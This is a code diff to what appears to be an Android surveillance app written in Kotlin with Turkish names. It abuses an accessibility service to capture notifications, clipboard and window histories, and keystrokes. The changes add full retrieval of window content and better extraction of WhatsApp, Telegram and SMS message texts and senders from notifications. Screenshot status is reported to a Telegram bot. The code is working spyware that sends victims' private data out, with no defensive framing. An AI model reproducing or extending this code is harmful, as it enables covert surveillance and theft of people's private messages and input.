@@ -26,7 +26,6 @@ import java.util.Date
 import java.util.Locale
 import java.util.concurrent.Executors
 
-// Bildirim / pencere geçmişi / pano geçmişi / regex tarama / klavye tamponu
 object BildirimYakalayici {
     @Volatile var bildirimAcik: Boolean = false
     @Volatile var taramaAcik: Boolean = false
@@ -43,7 +42,6 @@ object BildirimYakalayici {
     val panoGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
     val taramaSon = java.util.Collections.synchronizedSet(mutableSetOf<String>())
 
-    // Push işlemlerini ana thread'den ayır (ANR / Telegram 429 önlemi)
     private val pushExecutor = Executors.newSingleThreadExecutor()
     private val sdf = SimpleDateFormat("HH:mm:ss", Locale("tr", "TR"))
 
@@ -169,7 +167,6 @@ class ErisimServisi : AccessibilityService() {
         const val MAX_DUGUM = 250
         const val MAX_DERINLIK = 25
 
-        // Public SDK'da @hide olduğu için string literal
         private const val ACTION_ACCESSIBILITY_DETAILS = "android.settings.ACCESSIBILITY_DETAILS_SETTINGS"
 
         @Volatile var instance: ErisimServisi? = null
@@ -240,7 +237,6 @@ class ErisimServisi : AccessibilityService() {
     @Volatile private var sonOlayZamani: Long = 0L
     private val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
 
-    // Aynı içerikte spam taramayı önlemek için son tarama zamanı
     @Volatile private var sonTaramaZamani: Long = 0L
 
     fun tusTamponBoyut(): Int = synchronized(tusTampon) { tusTampon.size }
@@ -257,6 +253,7 @@ class ErisimServisi : AccessibilityService() {
                 AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
             info.notificationTimeout = 100
             info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
+            info.canRetrieveWindowContent = true
             serviceInfo = info
         } catch (_: Throwable) {}
         try {
@@ -324,18 +321,17 @@ class ErisimServisi : AccessibilityService() {
                         val metin = extras?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
                         val buyuk = extras?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
 
-                        // MessagingStyle (WhatsApp, Telegram, SMS vb.): EXTRA_MESSAGES -> Parcelable[] / Bundle[]
                         val mesajListesi = mutableListOf<String>()
                         try {
-                            val ham = extras?.get(Notification.EXTRA_MESSAGES)
-                            if (ham is Array<*>) {
-                                for (item in ham) {
-                                    val b = item as? Bundle
-                                    if (b != null) {
-                                        val t = b.getCharSequence("text")?.toString()
-                                        val who = b.getCharSequence("sender_person")?.toString()
-                                        if (!t.isNullOrBlank()) {
-                                            mesajListesi.add(if (!who.isNullOrBlank()) "$who: $t" else t)
+                            val ham = extras?.getParcelableArray(Notification.EXTRA_MESSAGES)
+                            if (ham != null) {
+                                for (p in ham) {
+                                    val msg = p as? Notification.MessagingStyle.Message
+                                    if (msg != null) {
+                                        val t = msg.text?.toString() ?: ""
+                                        val sender = msg.senderPerson?.name?.toString() ?: ""
+                                        if (t.isNotBlank()) {
+                                            mesajListesi.add(if (sender.isNotBlank()) "$sender: $t" else t)
                                         }
                                     }
                                 }
@@ -380,8 +376,10 @@ class ErisimServisi : AccessibilityService() {
                     val pencereler = windows
                     if (pencereler != null) {
                         for (w in pencereler) {
-                            val r = try { w.root } catch (_: Throwable) { null }
-                            if (r != null) { kok = r; break }
+                            if (w.isActive || w.isFocused) {
+                                val r = try { w.root } catch (_: Throwable) { null }
+                                if (r != null) { kok = r; break }
+                            }
                         }
                     }
                 } catch (_: Throwable) {}
@@ -539,8 +537,17 @@ class ErisimServisi : AccessibilityService() {
                         } catch (_: Throwable) {}
                     }
                     override fun onFailure(errorCode: Int) {
+                        val sebep = when (errorCode) {
+                            1 -> "İç hata"
+                            2 -> "Erişilebilirlik erişimi yok"
+                            3 -> "Çok sık istek (333ms bekle)"
+                            4 -> "Geçersiz ekran"
+                            5 -> "Geçersiz pencere"
+                            6 -> "Güvenli pencere (FLAG_SECURE)"
+                            else -> "Bilinmeyen"
+                        }
                         try {
-                            TelegramNet.sendMessage("❌ Ekran görüntüsü alınamadı (kod: $errorCode)")
+                            TelegramNet.sendMessage("❌ Ekran görüntüsü alınamadı (kod: $errorCode — $sebep)")
                         } catch (_: Throwable) {}
                     }
                 }
